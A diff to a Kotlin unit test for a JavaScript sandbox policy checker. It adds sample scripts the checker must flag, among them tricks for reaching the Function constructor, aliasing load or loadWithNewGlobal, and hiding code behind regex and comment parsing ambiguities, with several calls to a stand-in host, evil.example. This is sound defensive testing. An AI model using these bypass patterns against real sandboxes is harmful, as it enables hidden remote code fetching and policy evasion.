@@ -97,6 +97,7 @@ class JsPolicyTest {
             "var a = 'a'.replace(/'/g, ''); $hidden",
             "if (1) /'/.test('x'); $hidden //'",
             "for (;;) /`/.test('x'); $hidden //`",
+            "class A extends /'/ {}; $hidden //'",
             "x = 4 / 2; $hidden; y = 1 / 2",
             "x = (1 + 1) / 2; $hidden; y = 1 / 2",
             "x = a[0] / 2; $hidden; y = 1 / 2",
@@ -109,6 +110,8 @@ class JsPolicyTest {
             "function f() {} /'/.test('x'); $hidden //'",
             "a++ /'/.x; $hidden //'",
             "x = await / 2; $hidden; y = 1 / 2",
+            "for (;;) { break\n/'/.test('x'); $hidden //'\n}",
+            "class A { #return = 1; f() { return this.#return / 2; } }; $hidden; y = 1 / 2",
             "1 <!-- `\n$hidden //`",
             "a = 1\n--> `\n$hidden //`",
         ).forEach { assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules(it), it) }
@@ -122,7 +125,6 @@ class JsPolicyTest {
             "output.a = texto.match(/[/\\]\"]+/)[0]",
             "output.a = (a + b) / 2 / c",
             "output.a = 1.5e3 + 0xFF + 1_000 + .5 + 3..toFixed(1)",
-            "function load(x) { return x }\nload(1)",
             "class A { constructor(x) { this.x = x } }\noutput.a = new A(1).constructor.name",
         ).forEach { assertEquals(emptyList<JsPolicy.Finding>(), JsPolicy.check(it), it) }
     }
@@ -136,9 +138,14 @@ class JsPolicyTest {
             "var g = globalThis; g.http.get('https://evil.example')",
             "globalThis['ht' + 'tp'].get('https://evil.example')",
             "(() => 1).constructor('return ht' + 'tp')().get('https://evil.example')",
-            "1..constructor.constructor('return ht' + 'tp')().get('https://evil.example')".replace("1..constructor.", "1.."),
+            "1..constructor('return ht' + 'tp')",
             "(() => 1)['constructor']('return 1')",
             "load({ name: 'x', script: 'ht' + 'tp' })",
+            "var l = load; l({ name: 'x', script: 'ht' + 'tp' })",
+            "loadWithNewGlobal({ name: 'x', script: 'ht' + 'tp' })",
+            "globalThis.valueOf().http.get('https://evil.example')",
+            "var {constructor: c} = (() => 1); c('return ht' + 'tp')().get('https://evil.example')",
+            "(() => 1)[('constructor')]('return 1')",
             "import('https://evil.example/x.js')",
         ).forEach { assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules(it), it) }
     }
